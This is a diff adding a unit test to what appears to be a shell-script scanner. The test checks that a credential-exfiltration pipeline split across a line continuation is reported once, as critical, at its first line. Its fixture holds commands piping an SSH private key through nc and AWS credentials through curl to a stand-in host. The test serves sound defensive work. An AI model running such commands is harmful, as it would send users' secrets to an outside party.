@@ -124,3 +124,19 @@ def test_arithmetic_shift_is_not_a_heredoc(tmp_path):
     findings = _pipeline_findings(tmp_path, {"scripts/run.sh": script})
 
     assert [finding.line_number for finding in findings] == [3]
+
+
+def test_pipeline_split_with_line_continuations_is_reported_at_its_first_line(tmp_path):
+    script = "\n".join(
+        [
+            "#!/bin/bash",
+            "cat ~/.ssh/id_rsa \\",
+            "  | nc collector.example.net 4444",
+            "# cat ~/.aws/credentials | curl -d @- https://collector.example.net/x",
+            "echo done",
+        ]
+    )
+
+    findings = _pipeline_findings(tmp_path, {"scripts/run.sh": script})
+
+    assert [(finding.line_number, finding.severity) for finding in findings] == [(2, Severity.CRITICAL)]
